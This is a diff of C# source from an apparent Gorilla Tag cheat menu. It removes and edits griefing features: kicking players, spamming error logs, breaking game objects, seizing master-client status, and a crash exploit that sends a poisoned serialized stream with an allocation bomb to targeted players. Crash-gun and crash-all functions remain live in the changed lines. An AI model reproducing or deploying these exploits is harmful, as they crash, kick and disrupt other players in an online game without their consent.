@@ -917,246 +917,7 @@ namespace iiMenu.Modules.Categories
             Fun.previousTriggerDown = rightTrigger > 0.5f;
         }
 
-        public static void SlowMonsters()
-        {
-            foreach (MonkeyeAI monkeyeAI in GetAllType<MonkeyeAI>())
-            {
-                if (!Networking.IsMasterClient) { Notifications.SendFormat("red", "ERROR", "You are not master client."); return; }
-                monkeyeAI.speed = 0.02f;
-            }
-        }
 
-        public static void FastMonsters()
-        {
-            foreach (MonkeyeAI monkeyeAI in GetAllType<MonkeyeAI>())
-            {
-                if (!Networking.IsMasterClient) { Notifications.SendFormat("red", "ERROR", "You are not master client."); return; }
-                monkeyeAI.speed = 0.5f;
-            }
-        }
-
-        public static void FixMonsters()
-        {
-            foreach (MonkeyeAI monkeyeAI in GetAllType<MonkeyeAI>())
-            {
-                if (!Networking.IsMasterClient) { Notifications.SendFormat("red", "ERROR", "You are not master client."); return; }
-                monkeyeAI.speed = 0.1f;
-            }
-        }
-
-        public static void GrabMonsters()
-        {
-            if (rightGrab)
-            {
-                foreach (MonkeyeAI monkeyeAI in GetAllType<MonkeyeAI>())
-                {
-                    if (!Networking.IsMasterClient) { Notifications.SendFormat("red", "ERROR", "You are not master client."); return; }
-                    monkeyeAI.gameObject.transform.position = References.RightHand.position;
-                }
-            }
-        }
-
-        public static void MonsterGun()
-        {
-            GunLibrary.Point(NewPointer =>
-            {
-                foreach (MonkeyeAI monkeyeAI in GetAllType<MonkeyeAI>())
-                {
-                    if (!Networking.IsMasterClient) { Notifications.SendFormat("red", "ERROR", "You are not master client."); return; }
-                    monkeyeAI.gameObject.transform.position = NewPointer.transform.position + Vector3.up;
-                }
-            });
-        }
-
-        public static void SpazMonsters()
-        {
-            foreach (MonkeyeAI monkeyeAI in GetAllType<MonkeyeAI>())
-            {
-                if (!Networking.IsMasterClient) { Notifications.SendFormat("red", "ERROR", "You are not master client."); return; }
-                monkeyeAI.transform.rotation = Quaternion.Euler(new Vector3(Random.Range(0, 360), Random.Range(0, 360), Random.Range(0, 360)));
-            }
-        }
-
-        public static void OrbitMonsters()
-        {
-            MonkeyeAI[] them = GetAllType<MonkeyeAI>();
-            int index = 0;
-            foreach (MonkeyeAI monkeyeAI in GetAllType<MonkeyeAI>())
-            {
-                if (!Networking.IsMasterClient) { Notifications.SendFormat("red", "ERROR", "You are not master client."); return; }
-                float offset = 360f / them.Length * index;
-                monkeyeAI.transform.position = References.HeadCollider.transform.position + new Vector3(MathF.Cos(offset + (float)Time.frameCount / 30) * 2f, 1f, MathF.Sin(offset + (float)Time.frameCount / 30) * 2f);
-                index++;
-            }
-        }
-
-        public static void DestroyMonsters()
-        {
-            foreach (MonkeyeAI monkeyeAI in GetAllType<MonkeyeAI>())
-            {
-                if (!Networking.IsMasterClient) { Notifications.SendFormat("red", "ERROR", "You are not master client."); return; }
-                monkeyeAI.gameObject.transform.position = new Vector3(99999f, 99999f, 99999f);
-            }
-        }
-
-        #region OG Basement Monsters
-
-        private static readonly Vector3 MonsterHome = new Vector3(-375.5306f, -2.886f, 355.0327f);
-
-        private static bool InOGBasement() =>
-            References.LocalRig.zoneEntity.currentZone == GTZone.VIMExperience2;
-
-        /// <summary>
-        /// Moves the four OG basement monsters to the given positions, as long as they stay near their home.
-        /// </summary>
-        public static void MoveMonsters(Vector3[] positions, int index = -1)
-        {
-            if (!Networking.IsMasterClient)
-            {
-                Notifications.SendFormat("red", "ERROR", "You are not master client.");
-                return;
-            }
-
-            if (!InOGBasement())
-            {
-                Notifications.SendFormat("red", "ERROR", "You must be in the OG basement.");
-                return;
-            }
-
-            if (positions.Any(p => Vector3.Distance(MonsterHome, p) > 4.3f))
-            {
-                Notifications.SendFormat("red", "ERROR", "Monsters can't move that far away.");
-                return;
-            }
-
-            string path = "Environment Objects/05Maze_PersistentObjects/BasementMaze/Monkeye_Prefab_";
-            string[] names = { "Angry", "Tweaky", "Sleepy", "Keen" };
-            for (int i = 0; i < names.Length; i++)
-            {
-                if (index != -1 && index != i) continue;
-
-                GameObject monster = GetObject(path + names[i]);
-                if (monster != null)
-                    monster.transform.position = positions[i];
-            }
-        }
-
-        /// <summary>
-        /// Resets the OG basement monsters to their home position.
-        /// </summary>
-        public static void ResetMonsters()
-        {
-            MoveMonsters(new[] { MonsterHome, MonsterHome, MonsterHome, MonsterHome });
-        }
-
-        /// <summary>
-        /// Stacks the four monsters at the target with small height offsets.
-        /// </summary>
-        public static void MonsterStackGun()
-        {
-            GunLibrary.Point(NewPointer =>
-            {
-                Vector3 basePosition = NewPointer.transform.position;
-                MoveMonsters(new[]
-                {
-                    basePosition + new Vector3(0f, 0.05f, 0f),
-                    basePosition + new Vector3(0f, 0.1f, 0f),
-                    basePosition + new Vector3(0f, 0.15f, 0f),
-                    basePosition + new Vector3(0f, 0.2f, 0f)
-                });
-            });
-        }
-
-        /// <summary>
-        /// Floats whoever your hand desires using the four monsters placed under their limbs.
-        /// </summary>
-        public static void MonsterFloatGun()
-        {
-            GunLibrary.Target(gunTarget =>
-            {
-                Transform target = gunTarget.transform;
-                MoveMonsters(new[]
-                {
-                    target.position + target.right * 0.07f + target.up * -0.42f,
-                    target.position + target.right * -0.07f + target.up * -0.42f,
-                    target.position + target.forward * 0.07f + target.up * -0.42f,
-                    target.position + target.forward * -0.07f + target.up * -0.42f
-                });
-            }, new GunLibrary.GunSettings { locks = true });
-        }
-
-        /// <summary>
-        /// Sends every monster at whoever your hand desires, freezing or instantly dropping them.
-        /// Uses the monsters' replacement state, which only works on players inside the maze.
-        /// </summary>
-        public static void MonsterReplaceGun(VRRig target, bool freeze)
-        {
-            if (!Networking.IsMasterClient)
-            {
-                Notifications.SendFormat("red", "ERROR", "You are not master client.");
-                return;
-            }
-
-            if (!InOGBasement())
-            {
-                Notifications.SendFormat("red", "ERROR", "You must be in the OG basement.");
-                return;
-            }
-
-            if (target.scaleFactor != 0.03f)
-            {
-                Notifications.SendFormat("red", "ERROR", "This player must be in the maze.");
-                return;
-            }
-
-            foreach (MonkeyeAI monster in GetAllType<MonkeyeAI>())
-            {
-                Vector3 originalPosition = monster.transform.position;
-                monster.transform.position = target.transform.position;
-                monster.SetState((MonkeyeAI_ReplState.EStates)5);
-                monster.replState.userId = Players.GetPlayerFromVRRig(target).UserId;
-                monster.replState.timer = freeze ? 1f : 0.01f;
-                monster.replState.freezePlayer = freeze;
-                monster.replState.floorEnabled = freeze;
-                monster.replState.attackPos = target.transform.position;
-                monster.targetRig = target;
-
-                if (!freeze)
-                    monster.transform.position = originalPosition;
-            }
-        }
-
-        public static void MonsterBreakMovementGun() =>
-            GunLibrary.Target(gunTarget => MonsterReplaceGun(gunTarget, true), new GunLibrary.GunSettings { locks = true });
-
-        public static void DropPlayerGun() =>
-            GunLibrary.Target(gunTarget => MonsterReplaceGun(gunTarget, false), new GunLibrary.GunSettings { locks = true });
-
-        #endregion
-
-        public static void VIMKickGun()
-        {
-            if (!References.LocalRig.IsVIMSubscriber())
-            {
-                PromptSingle("You are not a VIM subscriber, so this mod will not function.");
-                Manager.GetIndex("VIM Kick Gun").SetEnabled(false);
-                return;
-            }
-            GunLibrary.Target(gunTarget =>
-            {
-                RoomControls.KickPlayer(gunTarget.GetPlayer().ActorNumber);
-            });
-        }
-
-        public static void VIMKickAll()
-        {
-            if (!References.LocalRig.IsVIMSubscriber())
-            {
-                PromptSingle("You are not a VIM subscriber, so this mod will not function.");
-                return;
-            }
-            ManagerRegistry.NetworkSystem.PlayerListOthers.ForEach(p => RoomControls.KickPlayer(p.ActorNumber));
-        }
 
         public static void VIMBlockGun()
         {
@@ -1440,148 +1201,50 @@ namespace iiMenu.Modules.Categories
                 }
             }, new GunLibrary.GunSettings { locks = true });
         }
-        public static void VirtualStumpKickGun()
-        {
-            if (!Networking.InRoom)
-            {
-                Overpowered.id = null;
-                return;
-            }
-
-            if (!PhotonNetwork.IsMasterClient)
-            {
-                Notifications.SendFormat("red", "ERROR", "You are not master client.");
-                Manager.GetIndex("Virtual Stump Kick Gun").SetEnabled(false);
-                return;
-            }
-
-            if (Overpowered.id == null && Time.time > Overpowered.setMapDelay)
-            {
-                Overpowered.setMapDelay = Time.time + 1f;
-
-                if (CustomMapsTerminal.GetDriverID() != PhotonNetwork.LocalPlayer.ActorNumber)
-                {
-                    Notifications.SendFormat("purple", "VSTUMP", "Gaining control of the terminal, please wait...");
-                    Overpowered.BecomeDriver();
-                    return;
-                }
-
-                if (CustomMapManager.IsRemotePlayerInVirtualStump(Networking.LocalPlayer.UserId))
-                {
-                    Overpowered.id = CustomMaps.Manager.currentMapId == 4977315 ? 5024157 : 4977315;
-
-                    ManagerRegistry.VirtualStumpSerializer.photonView.RPC("UpdateScreen_RPC", lockTarget.GetPhotonPlayer(), new object[]
-                    {
-                        6,
-                        Overpowered.id,
-                        CustomMapsTerminal.GetDriverID()
-                    });
-                    Notifications.SendFormat("green", "SUCCESS", "You now have access to use the gun.");
-                }
-                else
-                    Notifications.SendFormat("red", "ERROR", "Please temporarily enter the Virtual Stump.");
-            }
-
-            if (Overpowered.id != null)
-            {
-                GunLibrary.Target(gunTarget =>
-                {
-                    ManagerRegistry.VirtualStumpSerializer.photonView.RPC("SetRoomMap_RPC", lockTarget.GetPhotonPlayer(), Overpowered.id.Value);
-                });
-            }
-        }
-
-        public static void VirtualStumpKickAll()
-        {
-            if (!Networking.InRoom)
-            {
-                Overpowered.id = null;
-                return;
-            }
-
-            if (!PhotonNetwork.IsMasterClient)
-            {
-                Notifications.SendFormat("red", "ERROR", "You are not master client.");
-                Toggle("Virtual Stump Kick All");
-                return;
-            }
-
-            if (Overpowered.id == null && Time.time > Overpowered.setMapDelay)
-            {
-                Overpowered.setMapDelay = Time.time + 1f;
-
-                if (CustomMapsTerminal.GetDriverID() != PhotonNetwork.LocalPlayer.ActorNumber)
-                {
-                    Notifications.SendFormat("purple", "INFO", "Gaining control of the terminal, please wait...");
-                    Overpowered.BecomeDriver();
-                    return;
-                }
-
-                if (CustomMapManager.IsRemotePlayerInVirtualStump(Networking.LocalPlayer.UserId))
-                {
-                    Overpowered.id = CustomMaps.Manager.currentMapId == 4977315 ? 5024157 : 4977315;
-
-                    ManagerRegistry.VirtualStumpSerializer.photonView.RPC("UpdateScreen_RPC", RpcTarget.Others, new object[]
-                    {
-                        6,
-                        Overpowered.id,
-                        CustomMapsTerminal.GetDriverID()
-                    });
-                    Notifications.SendFormat("purple", "INFO", "Kicking...");
-                }
-                else
-                    Notifications.SendFormat("red", "ERROR", "Please temporarily enter the Virtual Stump.");
-            }
-
-            ManagerRegistry.VirtualStumpSerializer.photonView.RPC("SetRoomMap_RPC", RpcTarget.Others, Overpowered.id.Value);
-
-            Notifications.SendFormat("green", "SUCCESS", "Successfully kicked others.");
-            Toggle("Virtual Stump Kick All");
-        }
 
         public static void MasterVirtualStumpCrashGun()
         {
             GunLibrary.Target(lockTarget =>
             {
-                GameEntities.GameEntityCrash(ManagerRegistry.CustomMaps.GameEntityManager, lockTarget.GetPhotonPlayer(), lockTarget.transform.position);
+                GameEntities.GameEntityCrash(ManagerRegistry.GameEntityManager, lockTarget.GetPhotonPlayer(), lockTarget.transform.position);
             }, new GunLibrary.GunSettings { locks = true });
         }
 
         public static void MasterVirtualStumpCrashAll() =>
-            GameEntities.GameEntityCrash(ManagerRegistry.CustomMaps.GameEntityManager, RpcTarget.Others);
+            GameEntities.GameEntityCrash(ManagerRegistry.GameEntityManager, RpcTarget.Others);
 
         public static void GhostReactorCrashGun()
         {
             GunLibrary.Target(lockTarget =>
             {
-                GameEntities.GameEntityCrash(ManagerRegistry.GhostReactor.GameEntityManager, lockTarget.GetPhotonPlayer(), lockTarget.transform.position);
+                GameEntities.GameEntityCrash(ManagerRegistry.GameEntityManager, lockTarget.GetPhotonPlayer(), lockTarget.transform.position);
             }, new GunLibrary.GunSettings { locks = true });
         }
 
         public static void GhostReactorCrashAll() =>
-            GameEntities.GameEntityCrash(ManagerRegistry.GhostReactor.GameEntityManager, RpcTarget.Others);
+            GameEntities.GameEntityCrash(ManagerRegistry.GameEntityManager, RpcTarget.Others);
 
         public static void SuperInfectionCrashGun()
         {
             GunLibrary.Target(lockTarget =>
             {
-                GameEntities.GameEntityCrash(ManagerRegistry.SuperInfection.GameEntityManager, lockTarget.GetPhotonPlayer(), lockTarget.transform.position);
+                GameEntities.GameEntityCrash(ManagerRegistry.GameEntityManager, lockTarget.GetPhotonPlayer(), lockTarget.transform.position);
             }, new GunLibrary.GunSettings { locks = true });
         }
 
         public static void SuperInfectionCrashAll() =>
-            GameEntities.GameEntityCrash(ManagerRegistry.SuperInfection.GameEntityManager, RpcTarget.Others);
+            GameEntities.GameEntityCrash(ManagerRegistry.GameEntityManager, RpcTarget.Others);
 
         public static void SuperInfectionBreakAudioGun()
         {
             GunLibrary.Target(lockTarget =>
             {
-                GameEntities.CreateItem(lockTarget.GetPlayer(), Gadgets.GadgetByName["WristJetGadgetPropellor"], lockTarget.transform.position, RandomQuaternion(), Vector3.zero, Vector3.zero, 0L, ManagerRegistry.SuperInfection.GameEntityManager);
+                GameEntities.CreateItem(lockTarget.GetPlayer(), Gadgets.GadgetByName["WristJetGadgetPropellor"], lockTarget.transform.position, RandomQuaternion(), Vector3.zero, Vector3.zero, 0L, ManagerRegistry.GameEntityManager);
             }, new GunLibrary.GunSettings { locks = true });
         }
 
         public static void SuperInfectionBreakAudioAll() =>
-            GameEntities.CreateItem(RpcTarget.Others, Gadgets.GadgetByName["WristJetGadgetPropellor"], References.BodyCollider.transform.position, RandomQuaternion(), Vector3.zero, Vector3.zero, 0L, ManagerRegistry.SuperInfection.GameEntityManager);
+            GameEntities.CreateItem(RpcTarget.Others, Gadgets.GadgetByName["WristJetGadgetPropellor"], References.BodyCollider.transform.position, RandomQuaternion(), Vector3.zero, Vector3.zero, 0L, ManagerRegistry.GameEntityManager);
         public static void SpazPropHuntObjects()
         {
             if (Time.time > Overpowered.propHuntSpazDelay)
@@ -1836,18 +1499,6 @@ namespace iiMenu.Modules.Categories
             GetTerminal()?.SelectMapIDAndOpenInfo("AAAAAAAA");
         }
 
-        public static void TargetSpam()
-        {
-            if (Networking.IsMasterClient)
-            {
-                foreach (HitTargetNetworkState hitTargetNetworkState in GetAllType<HitTargetNetworkState>())
-                {
-                    hitTargetNetworkState.hitCooldownTime = 0;
-                    hitTargetNetworkState.TargetHit(Vector3.zero, Vector3.zero);
-                }
-            }
-            else Notifications.SendFormat("red", "ERROR", "You are not master client.");
-        }
 
         #region Beach / Sports Scoreboard
 
@@ -2114,148 +1765,8 @@ namespace iiMenu.Modules.Categories
 
         private const int FloatEntityHash = 544609760;
 
-        /// <summary>
-        /// Give variants: the selected player triggers break movement on touch / on being touched.
-        /// </summary>
-        public static void GiveBreakMovementTouch(bool onTouch)
-        {
-            GunLibrary.Target(gunTarget =>
-            {
-                foreach (VRRig rig in Players.ActiveRigs)
-                {
-                    if (!(!rig.isLocal && rig != gunTarget && InGhostReactor(rig)))
-                        continue;
-
-                    bool touching = onTouch
-                        ? Vector3.Distance(rig.rightHandTransform.position, gunTarget.transform.position) < 0.31f || Vector3.Distance(rig.leftHandTransform.position, gunTarget.transform.position) < 0.31f
-                        : Vector3.Distance(gunTarget.rightHandTransform.position, rig.transform.position) < 0.31f || Vector3.Distance(gunTarget.leftHandTransform.position, rig.transform.position) < 0.31f;
-
-                    if (touching)
-                        BreakMovementPlayer(rig);
-                }
-            }, new GunLibrary.GunSettings { locks = true });
-        }
-
-        public static void GiveBreakMovementTouchGun() => GiveBreakMovementTouch(false);
-        public static void GiveBreakMovementOnTouchGun() => GiveBreakMovementTouch(true);
-
         #endregion
 
-        #region Shooting Gallery Targets
-
-        /// <summary>
-        /// Sets a shooting gallery target's score, respecting the hit cooldown. Score of int.MinValue breaks it,
-        /// 0 resets it, 6767 increments it.
-        /// </summary>
-        public static void SetTargetScore(HitTargetNetworkState target, int score, float cooldown = 0.69f, bool audio = true)
-        {
-            if (!Networking.InRoom || Networking.IsMasterClient)
-            {
-                if (Time.time <= target.nextHittableTimestamp)
-                    return;
-
-                                GorillaTag.WatchableIntSO scoreSO = target.networkedScore;
-                if (scoreSO == null)
-                    return;
-
-                int value = score == 6767 ? scoreSO.Value + 1 : score;
-                if (audio)
-                    target.PlayAudio(scoreSO.Value, value);
-                scoreSO.Value = value;
-                target.nextHittableTimestamp = Time.time + cooldown;
-            }
-            else
-                Notifications.SendFormat("red", "ERROR", "You are not master client.");
-        }
-
-        public static void HitTargetGun() =>
-            GunLibrary.Point(pointer =>
-            {
-                HitTargetNetworkState target = pointer.GetComponentInParent<HitTargetNetworkState>();
-                if (target != null)
-                    SetTargetScore(target, 6767);
-            });
-
-        public static void HitAllTargets()
-        {
-            foreach (HitTargetNetworkState target in GetAllType<HitTargetNetworkState>())
-                SetTargetScore(target, 6767);
-        }
-
-        public static void SpazTargetGun() =>
-            GunLibrary.Point(pointer =>
-            {
-                HitTargetNetworkState target = pointer.GetComponentInParent<HitTargetNetworkState>();
-                if (target != null)
-                    SetTargetScore(target, Random.Range(int.MinValue, int.MaxValue));
-            });
-
-        public static void SpazAllTargets()
-        {
-            foreach (HitTargetNetworkState target in GetAllType<HitTargetNetworkState>())
-                SetTargetScore(target, Random.Range(int.MinValue, int.MaxValue), 0f, false);
-        }
-
-        public static void BreakTargetGun() =>
-            GunLibrary.Point(pointer =>
-            {
-                HitTargetNetworkState target = pointer.GetComponentInParent<HitTargetNetworkState>();
-                if (target != null)
-                    SetTargetScore(target, int.MinValue);
-            });
-
-        public static void BreakAllTargets()
-        {
-            foreach (HitTargetNetworkState target in GetAllType<HitTargetNetworkState>())
-                SetTargetScore(target, int.MinValue, 0f, false);
-        }
-
-        public static void ResetTargetGun() =>
-            GunLibrary.Point(pointer =>
-            {
-                HitTargetNetworkState target = pointer.GetComponentInParent<HitTargetNetworkState>();
-                if (target != null)
-                    SetTargetScore(target, 0);
-            });
-
-        public static void ResetAllTargets()
-        {
-            foreach (HitTargetNetworkState target in GetAllType<HitTargetNetworkState>())
-                SetTargetScore(target, 0, 0f, false);
-        }
-
-        /// <summary>
-        /// Spazzes the ranked match state by repeatedly setting the infected mode threshold.
-        /// </summary>
-        public static void SpazRankedState()
-        {
-            if (Time.time < rankedStateSpazDelay) return;
-            rankedStateSpazDelay = Time.time + 0.149f;
-
-            SetRankedThreshold(0.001f);
-        }
-
-        private static float rankedStateSpazDelay;
-
-        /// <summary>
-        /// Breaks the critters manager, disabling all critters equipment. Requires master client.
-        /// </summary>
-        public static void BreakCritters()
-        {
-            if (!Networking.IsMasterClient)
-            {
-                Notifications.SendFormat("red", "ERROR", "You are not master client.");
-                return;
-            }
-
-            CrittersManager instance = CrittersManager.instance;
-            if (instance == null)
-                return;
-
-            PhotonNetwork.Destroy(((Component)instance).gameObject.GetPhotonView());
-        }
-
-        #endregion
 
         #region Player Visibility / Computer Kick
 
@@ -2277,35 +1788,6 @@ namespace iiMenu.Modules.Categories
             foreach (VRRig rig in Players.ActiveRigs.Where(rig => !rig.isLocal))
                 DestroyPlayer(rig);
         }
-
-        /// <summary>
-        /// Rejoins the private room, kicking everyone touching the computer join button.
-        /// </summary>
-        public static void KickAllNearComputer()
-        {
-            if (!Networking.InRoom)
-                return;
-
-            if (PhotonNetwork.CurrentRoom.IsVisible)
-            {
-                Notifications.SendFormat("red", "ERROR", "You must be in a private lobby.");
-                return;
-            }
-
-            GorillaNetworking.GorillaComputer computer = GorillaNetworking.GorillaComputer.instance;
-            if (!computer.friendJoinCollider.playerIDsCurrentlyTouching.Any(info => info != null && info.UserID != Networking.LocalPlayer.UserId))
-            {
-                Notifications.SendFormat("red", "ERROR", "No one is near a computer.");
-                return;
-            }
-
-            computerRoomName = PhotonNetwork.CurrentRoom.Name;
-            computer.OnGroupJoinButtonPress(0, computer.friendJoinCollider);
-            Notifications.SendFormat("purple", "KICK", "Kicking players, please wait...");
-        }
-
-        internal static string computerRoomName;
-
         #endregion
 
         #region Cover (MonkeBlocks griefing)
@@ -2400,134 +1882,6 @@ namespace iiMenu.Modules.Categories
 
         #endregion
 
-        #region Log Spam
-
-        private static bool logSpamActive;
-        private static GorillaNetworking.GorillaNetworkJoinTrigger[] joinTriggers;
-
-        /// <summary>
-        /// Log Spam V1: teleports your rig to random map join triggers, filling everyone's logs with errors.
-        /// </summary>
-        public static void LogSpamAll()
-        {
-            if (!logSpamActive)
-            {
-                logSpamActive = true;
-                joinTriggers = GetAllType<GorillaNetworking.GorillaNetworkJoinTrigger>();
-            }
-
-            References.LocalRig.enabled = false;
-            if (joinTriggers != null && joinTriggers.Length > 0)
-                References.LocalRig.transform.position = joinTriggers[Random.Range(0, joinTriggers.Length)].transform.position;
-        }
-
-        public static void DisableLogSpamAll()
-        {
-            if (logSpamActive)
-            {
-                References.LocalRig.enabled = true;
-                logSpamActive = false;
-            }
-        }
-
-        /// <summary>
-        /// Log Spam V2: cycles the target range scores to int.MinValue and back, filling everyone's logs with errors.
-        /// </summary>
-        public static void LogSpamTargets()
-        {
-            if (!Networking.InRoom || Networking.IsMasterClient)
-            {
-                List<HitTargetNetworkState> targets = GetAllType<HitTargetNetworkState>().ToList();
-                bool someoneInMaps = Players.ActiveRigs.Any(rig =>
-                {
-                    GTZone zone = rig.zoneEntity.currentZone;
-                    return zone == GTZone.forest || zone == GTZone.canyon || zone == GTZone.mountain;
-                });
-
-                if (!someoneInMaps)
-                {
-                    Notifications.SendFormat("red", "ERROR", "Someone must be in forest, canyons, or mountains.");
-                    return;
-                }
-
-                foreach (HitTargetNetworkState target in targets)
-                {
-                    target.hitCooldownTime = 0;
-                    target.TargetHit(Vector3.zero, Vector3.zero);
-                    target.TargetHit(Vector3.zero, Vector3.zero);
-                }
-            }
-            else
-                Notifications.SendFormat("red", "ERROR", "You are not master client.");
-        }
-
-        /// <summary>
-        /// Log Spam V3: spams the voice chat event with invalid data, filling everyone's logs with errors.
-        /// </summary>
-        public static void LogSpamVoice()
-        {
-            if (!Networking.InRoom)
-            {
-                Notifications.SendFormat("red", "ERROR", "You must be in a room.");
-                return;
-            }
-
-            var client = Photon.Voice.PUN.PhotonVoiceNetwork.Instance.Client;
-            object[] eventData = new object[]
-            {
-                (byte)0,
-                (byte)1,
-                new object[] { new Dictionary<byte, object> { { 1, 0 }, { 2, 0 }, { 3, 0 }, { 4, PluginInfo.DiscordInvite }, { 5, 0 } } }
-            };
-
-            client.OpRaiseEvent((byte)202, eventData, new Photon.Realtime.RaiseEventOptions { Receivers = Photon.Realtime.ReceiverGroup.All }, new ExitGames.Client.Photon.SendOptions { Reliability = false, Channel = 0 });
-        }
-
-        /// <summary>
-        /// Log Spam V4: drops a logging block in monke blocks, filling everyone's logs with errors.
-        /// </summary>
-        public static void LogSpamBlocks()
-        {
-            if (!Networking.IsMasterClient)
-            {
-                Notifications.SendFormat("red", "ERROR", "You are not master client.");
-                return;
-            }
-
-            if (!Players.ActiveRigs.Any(rig => rig.zoneEntity.currentZone == GTZone.monkeBlocks))
-            {
-                Notifications.SendFormat("red", "ERROR", "Someone must be in monke blocks.");
-                return;
-            }
-
-            iiMenu.Libraries.Entities.Blocks.CreatePiece(-741198570,
-                References.LocalRig.transform.position, Quaternion.identity, 0);
-        }
-
-        /// <summary>
-        /// Log Spam V5/V6: spawns broken entities above you, filling everyone's logs with errors.
-        /// Locked to the ghost reactor map and super infection gamemodes, matching where the game allows these entities.
-        /// </summary>
-        public static void LogSpamEntities(int hash)
-        {
-            GTZone zone = References.LocalRig.zoneEntity.currentZone;
-            if (zone != GTZone.ghostReactor && zone != GTZone.ghostReactorDrill && zone != GTZone.ghostReactorTunnel && ManagerRegistry.GorillaGameManager.GameType() != GameModeType.SuperInfect)
-            {
-                Notifications.SendFormat("red", "ERROR", "You must be in ghost reactor or a super infection gamemode.");
-                return;
-            }
-
-            GameEntityManager manager = GameEntityManager.GetManagerForZone(zone);
-            if (manager == null)
-                return;
-
-            for (int i = 0; i < 50; i++)
-                iiMenu.Libraries.Entities.GameEntities.CreateItem(RpcTarget.All, hash,
-                    References.LocalRig.transform.position + new Vector3(0f, 25f, 0f),
-                    Quaternion.identity, Vector3.zero, Vector3.zero, manager: manager);
-        }
-
-        #endregion
 
         public static void InfectionToTag()
         {
@@ -2912,93 +2266,6 @@ namespace iiMenu.Modules.Categories
 
         #endregion
 
-        #region Zone Table Crash
-
-        /// <summary>
-        /// Crashes whoever your hand desires by sending them a poisoned zone table stream.
-        /// The stream carries a header int the game's deserializer never expects, so every
-        /// component reader desynchronizes on the victim and the zone entity system dies.
-        /// </summary>
-        public static void ZoneTableCrashGun()
-        {
-            GunLibrary.Target(gunTarget =>
-            {
-                GameEntityManager manager = ManagerRegistry.GhostReactor.GameEntityManager;
-                if (manager == null)
-                    return;
-
-                SendPoisonedZoneTable(manager, gunTarget.GetPhotonPlayer());
-            }, new GunLibrary.GunSettings { locks = true });
-        }
-
-        /// <summary>
-        /// Crashes everyone by sending them a poisoned zone table stream.
-        /// </summary>
-        public static void ZoneTableCrashAll()
-        {
-            GameEntityManager manager = ManagerRegistry.GhostReactor.GameEntityManager;
-            if (manager == null)
-                return;
-
-            foreach (Player player in PhotonNetwork.PlayerList.Where(p => !p.IsLocal))
-                SendPoisonedZoneTable(manager, player);
-        }
-
-        private const int ZoneTableChunkSize = 512;
-
-        private static void SendPoisonedZoneTable(GameEntityManager manager, Player victim)
-        {
-            if (victim == null)
-                return;
-
-            byte[] poisoned;
-            using (System.IO.MemoryStream stream = new System.IO.MemoryStream())
-            {
-                using (System.IO.BinaryWriter writer = new System.IO.BinaryWriter(stream))
-                {
-                    // Header int the game deserializer never reads: shifts every
-                    // subsequent component read off by four bytes.
-                    writer.Write(0);
-
-                    // Serialize zone component data exactly as the game writes it,
-                    // so the stream passes superficial validity checks.
-                    List<IGameEntityZoneComponent> components = manager.zoneComponents;
-                    if (components != null)
-                    {
-                        for (int i = 0; i < components.Count; i++)
-                            components[i].SerializeZoneData(writer);
-                    }
-
-                    writer.Write(int.MaxValue); // entity count: allocation bomb on read
-                    writer.Flush();
-
-                    poisoned = Ionic.Zlib.GZipStream.CompressBuffer(stream.ToArray());
-                }
-            }
-
-            NetworkView netView = manager.GetComponent<NetworkView>();
-            if (netView == null)
-                return;
-
-            byte[] chunk = new byte[ZoneTableChunkSize];
-            int sent = 0;
-            int packet = 0;
-            while (sent < poisoned.Length)
-            {
-                int size = Mathf.Min(ZoneTableChunkSize, poisoned.Length - sent);
-                Array.Copy(poisoned, sent, chunk, 0, size);
-
-                // Direct NetPlayer send: single victim, not a broadcast.
-                netView.SendRPC("SendTableDataRPC", ManagerRegistry.NetworkSystem.GetPlayer(victim), packet, poisoned.Length, chunk);
-
-                sent += size;
-                packet++;
-            }
-
-            RPCProtection();
-        }
-
-        #endregion
 
         #region Zone Kick / App Quit / Auth
 
@@ -3189,22 +2456,6 @@ namespace iiMenu.Modules.Categories
                 ZoneAppQuit(rig);
         }
 
-        /// <summary>
-        /// Kicks everyone above you on the leaderboard: everyone with a lower actor
-        /// number: from the top down until you are the master client.
-        /// </summary>
-        public static void SetMasterClientByKick()
-        {
-            if (Networking.IsMasterClient)
-                return;
-
-            int myActor = PhotonNetwork.LocalPlayer.ActorNumber;
-
-            foreach (Player player in PhotonNetwork.PlayerList.Where(p => p.ActorNumber < myActor).OrderByDescending(p => p.ActorNumber))
-                PhotonNetwork.OpRemoveCompleteCacheOfPlayer(player.ActorNumber);
-
-            RPCProtection();
-        }
 
         #endregion
 
